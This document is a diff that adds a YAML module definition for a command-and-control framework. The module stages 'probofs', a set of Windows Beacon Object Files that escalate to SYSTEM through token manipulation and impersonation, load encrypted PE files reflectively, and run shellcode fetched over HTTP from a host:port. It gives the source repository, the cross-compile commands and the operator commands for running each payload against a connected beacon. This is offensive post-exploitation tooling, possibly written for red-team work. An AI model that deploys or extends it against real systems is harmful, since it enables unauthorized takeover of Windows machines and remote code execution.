@@ -1,0 +1,39 @@
+name: probofs
+description: |
+  probofs - Black Basalt Beacon Object Files pro suite.
+
+  Compiles and stages the probofs COFF BOFs (Windows beacon): probofs_getsystem
+  (SYSTEM escalation via token manipulation), probofs_sudo (SYSTEM escalation
+  via impersonation), probofs_loader (HTTP-served encrypted PE reflective
+  loader), probofs_loader_fluc (module-fluctuation loader) and
+  probofs_shellcodeloader (HTTP-served shellcode runner).
+
+  First-time setup is automatic: the lazyaddon clones
+  https://github.com/grisuno/probofs into external/.exploit/probofs and
+  cross-compiles every .x64.o with the probofs build flags.
+
+  Operator flow (beacon connected):
+    probofs                          stage every probofs BOF (primary usage)
+    bof_stage probofs_getsystem      re-stage one BOF from the catalog
+    bof_run probofs_getsystem <beacon_id> [--wait 30]
+    bof_run probofs_loader <beacon_id> host:port,cipher.bin,key.bin --wait 40
+    bof_run probofs_shellcodeloader <beacon_id> port,dll,func,host:port,shellcode.bin --wait 60
+  Every staged name is listed with bof_catalog and bof_list.
+author: Grisuno
+version: "1.0"
+enabled: true
+os: windows
+trigger: []
+category: "10. Command & Control"
+module_type: payload
+tool:
+  name: probofs BOF Suite
+  repo_url: https://github.com/grisuno/probofs.git
+  install_path: external/.exploit/probofs
+  install_command: >-
+    x86_64-w64-mingw32-gcc -c -fno-stack-protector -s -O2 -masm=intel getsystem.c -o getsystem.x64.o &&
+    x86_64-w64-mingw32-gcc -c -fno-stack-protector -s -O2 -masm=intel loader.c -o loader.x64.o &&
+    x86_64-w64-mingw32-gcc -c -fno-stack-protector -s -O2 -masm=intel loader_fluc.c -o loader_fluc.x64.o &&
+    x86_64-w64-mingw32-gcc -c -fno-stack-protector -s -O2 -masm=intel shellcodeloader.c -o shellcodeloader.x64.o &&
+    x86_64-w64-mingw32-gcc -c -fno-stack-protector -s -O2 -masm=intel sudo.c -o sudo.x64.o
+  execute_command: bash ../../../scripts/stage_probofs_bofs.sh
